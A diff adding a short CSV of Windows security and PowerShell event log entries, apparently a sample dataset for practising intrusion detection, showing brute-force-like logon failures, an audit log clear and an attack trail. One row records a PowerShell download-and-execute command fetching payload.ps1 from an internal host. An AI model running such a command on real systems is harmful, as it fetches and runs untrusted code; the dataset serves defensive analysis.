@@ -1,0 +1,11 @@
+TimeCreated,EventID,Account,SourceIP,LogName,Message
+2026-11-20 08:01:03,4625,jsmith,10.0.0.22,Security,An account failed to log on.
+2026-11-20 08:01:40,4625,jsmith,10.0.0.22,Security,An account failed to log on.
+2026-11-20 08:02:10,4625,jsmith,10.0.0.22,Security,An account failed to log on.
+2026-11-20 08:02:45,4624,jsmith,10.0.0.22,Security,An account was successfully logged on.
+2026-11-20 08:15:00,4625,guest,10.0.0.31,Security,An account failed to log on.
+2026-11-20 09:30:12,1102,admin,10.0.0.15,Security,The audit log was cleared.
+2026-11-20 10:05:44,4624,admin,10.0.0.15,Security,An account was successfully logged on.
+2026-11-20 10:06:02,4104,admin,,Microsoft-Windows-PowerShell/Operational,"Creating Scriptblock text (1 of 1): IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.99/payload.ps1')"
+2026-11-20 10:06:03,4104,admin,,Microsoft-Windows-PowerShell/Operational,"Creating Scriptblock text (1 of 1): Get-Process | Where-Object {$_.CPU -gt 10}"
+2026-11-20 11:00:00,4624,jdoe,10.0.0.40,Security,An account was successfully logged on.
